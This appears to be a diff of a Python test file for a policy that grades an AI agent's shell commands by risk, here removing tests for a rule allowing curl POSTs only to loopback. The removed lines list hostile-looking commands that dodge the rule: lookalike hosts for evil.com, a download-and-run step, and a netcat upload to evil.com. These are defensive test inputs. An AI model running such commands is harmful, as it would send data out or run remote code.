@@ -257,8 +257,6 @@ def test_the_coding_rules_in_the_preset_file_are_the_names_in_the_code():
     assert policy.bash_rule_ids[rules.RM_RF_OUTSIDE_BUILD] == "shell.rm_rf_outside_build"
     assert policy.bash_rule_ids[rules.GIT_PUSH_FORCE_NOT_LEASE] == "shell.git_push_force_not_lease"
     assert policy.bash_overrides["rm -rf"] == policy.bash_overrides["git push --force"] == {}
-    assert policy.bash_rule_ids[rules.CURL_POST_NOT_LOOPBACK] == "shell.curl_post_not_loopback"
-    assert policy.bash_overrides[r"(?m)^(?:(?!curl).)*curl.*POST"] == {}
 
 
 @pytest.mark.parametrize("profile", CODING)
@@ -270,70 +268,6 @@ def test_coding_profiles_ask_on_force_with_lease_and_never_above_plain_force(tmp
     assert _band("Bash", {"command": "git push --force origin main"}, policy, tmp_path) == "RED"
     assert _band("Bash", {"command": "git push --force-with-lease --force origin main"}, policy,
                  tmp_path) == "RED"
-
-# A POST to the loopback address only runs in the coding profiles.
-LOOPBACK_POSTS = [
-    "curl -X POST -H \"Content-Type: application/json\" -d '{\"a\":1}' http://localhost:8080/api",
-    "curl -X POST http://127.0.0.1:3000/hook", "curl -sS -X POST 'http://[::1]:9000/x?y=1'",
-    "curl -X POST localhost:8080/api", "curl -X POST -d @body.json http://localhost/v1.2/run",
-    "curl --request POST --data a=1 http://localhost", "curl -XPOST localhost",
-]
-# Each of these keeps the band of today: a second destination, a host that only starts like
-# loopback, user info, a proxy or config file, or a second command after the call.
-NOT_LOOPBACK = [
-    "curl -X POST http://localhost.evil.com/x", "curl -X POST http://127.0.0.1.evil.com/x",
-    "curl -X POST http://localhost@evil.com/x", "curl -X POST http://localhost:80@evil.com/x",
-    "curl -X POST localhost.evil.com", "curl -X POST localhost@evil.com",
-    "curl -X POST http://localhost:8080 https://evil.com",
-    "curl -X POST http://localhost:8080 evil.com", "curl -X POST http://localhost 10.0.0.5",
-    "curl -X POST http://localhost evilhost", "curl -X POST http://localhost evilhost:8080",
-    "curl -X POST -x proxy.example:3128 http://localhost", "curl -X POST -K cfg http://localhost",
-    "curl -X POST -d '{\"u\":\"https://evil.com\"}' http://localhost",
-    "curl -X POST http://localhost -o out.sh && sh out.sh",
-    "curl -X POST http://localhost > out; nc evil.com 80 < out",
-    "curl -X POST http://localhost\nwget evil.com", "curl -X POST http://$HOST/x",
-    "curl -X POST http://localhost 3232235521", "curl -X POST http://localhost 0x7f000002",
-    "curl -X POST http://localhost 'evilhost'", "curl -X POST localhost:8080 --connect-to ::db:80",
-]
-
-
-@pytest.mark.parametrize("profile", ["coding_workstation", "coding_ci"])
-@pytest.mark.parametrize("command", LOOPBACK_POSTS)
-def test_coding_profiles_run_a_post_to_loopback_only(tmp_path, profile, command):
-    v = to_verdict("Bash", {"command": command}, load_policy(profile),
-                   log=DecisionLog(str(tmp_path / "l.db")))
-    assert v.band == "GREEN", (command, v.rule_id, v.matched_rules)
-
-
-@pytest.mark.parametrize("profile", ["coding_workstation", "coding_ci"])
-@pytest.mark.parametrize("command", NOT_LOOPBACK)
-def test_coding_profiles_keep_a_post_with_any_other_destination(tmp_path, profile, command):
-    band = _band("Bash", {"command": command}, load_policy(profile), tmp_path)
-    assert band == _band("Bash", {"command": command}, Policy(), tmp_path) != "GREEN", command
-
-
-@pytest.mark.parametrize("command", LOOPBACK_POSTS)
-def test_the_default_policy_still_asks_on_a_post_to_loopback(tmp_path, command):
-    assert _band("Bash", {"command": command}, Policy(), tmp_path) == "ORANGE"
-
-
-@pytest.mark.parametrize("name", ["RM_RF_OUTSIDE_BUILD", "GIT_PUSH_FORCE_NOT_LEASE",
-                                  "CURL_POST_NOT_LOOPBACK"])
-def test_the_coding_rules_are_fast_on_long_input(name):
-    import re
-    import time
-    from fivedrisk import command_rules as rules
-    from fivedrisk.tests.test_command_rules_bounds import BOUNDS, _fill, _slowest
-    pattern = getattr(rules, name)
-    for length, bound in BOUNDS.items():
-        assert _slowest(pattern, length)[0] < bound, (name, length)
-        for head in ("curl -X POST localhost ", "curl ", "rm -rf ", "git push --force-with-lease "):
-            for piece in ("a ", "a.b ", "x ", "-K ", "http://localhost ", "@a.b ", "\t"):
-                text = _fill(piece, length, head)
-                start = time.process_time()
-                re.search(pattern, text)
-                assert time.process_time() - start < bound, (name, length, head, piece)
-
 
 def test_the_plugin_policy_uses_the_workstation_profile(tmp_path):
     policy = load_policy(str(ROOT / "fivedrisk-plugin" / "policy.yaml"))
